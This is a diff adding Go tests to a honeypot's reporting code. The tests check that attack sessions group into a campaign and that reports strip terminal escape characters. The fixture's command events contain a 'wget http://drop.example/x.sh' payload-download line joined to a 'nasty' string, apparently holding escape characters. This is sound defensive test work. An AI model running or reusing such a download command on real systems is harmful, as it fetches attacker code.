@@ -13,6 +13,7 @@ import (
 	"time"
 
 	"github.com/the-it-dept/honeypot/internal/event"
+	"github.com/the-it-dept/honeypot/internal/evidence"
 	"github.com/the-it-dept/honeypot/internal/store"
 )
 
@@ -198,5 +199,58 @@ func TestSampledAndUnverified(t *testing.T) {
 	var out bytes.Buffer
 	if err := Sessions(t.Context(), &out, io.Discard, dir, time.Time{}, store.Filter{}, 9, true, false); err != nil || strings.Count(out.String(), "(the source may be forged)") != 3 {
 		t.Errorf("%v\n%s", err, out.String())
+	}
+}
+
+func TestReportOfTheEvidence(t *testing.T) {
+	now := time.Now()
+	book := evidence.New()
+	var all []event.Event
+	for i, a := range []string{"198.51.100.7", "203.0.113.9", "192.0.2.60"} {
+		for _, e := range attack(fmt.Sprint("s", i), now.Add(time.Duration(i-3)*time.Second)) {
+			e.SrcIP = netip.MustParseAddr(a)
+			if e.Kind == event.Command {
+				e.Command = "wget http://drop.example/x.sh; echo " + nasty
+			}
+			book.Write(e)
+			all = append(all, e)
+		}
+	}
+	x, err := Summarise(t.Context(), logs(t, all...), now.Add(-time.Hour), store.Filter{}, 5)
+	if err != nil {
+		t.Fatal(err)
+	}
+	x.Add(book, now.Add(-time.Hour), 5)
+	l := book.Campaigns(time.Time{})
+	if len(l) != 1 {
+		t.Fatalf("%d campaigns", len(l))
+	}
+	var text, list, one, none bytes.Buffer
+	for _, err := range []error{x.Text(&text, 5), Campaigns(&list, l, false), Campaign(&one, l[0], false), Campaigns(&none, nil, true)} {
+		if err != nil {
+			t.Fatal(err)
+		}
+	}
+	for name, out := range map[string]string{"report": text.String(), "list": list.String(), "campaign": one.String()} {
+		if !strings.Contains(out, l[0].ID) || !strings.Contains(out, "drop.example/x.sh") || !strings.Contains(out, "3 sessions from 3 networks") {
+			t.Errorf("the %s lacks the campaign:\n%s", name, out)
+		}
+		if strings.ContainsAny(out, "\x1b\a\u202e") {
+			t.Errorf("the %s is not safe to print: %q", name, out)
+		}
+	}
+	if !strings.Contains(text.String(), "New: never seen here before") {
+		t.Errorf("nothing is new:\n%s", text.String())
+	}
+	if none.String() != "[]\n" {
+		t.Errorf("no campaigns are %q", none.String())
+	}
+}
+
+func TestCountsThatAreNotExact(t *testing.T) {
+	var b bytes.Buffer
+	(&printer{w: &b}).list("Passwords", []store.Item{{Key: "often", N: 9}, {Key: "once", N: 64, Err: 61}})
+	if s := b.String(); !strings.Contains(s, " 9  often") || !strings.Contains(s, "3-64  once") {
+		t.Errorf("%s", s)
 	}
 }
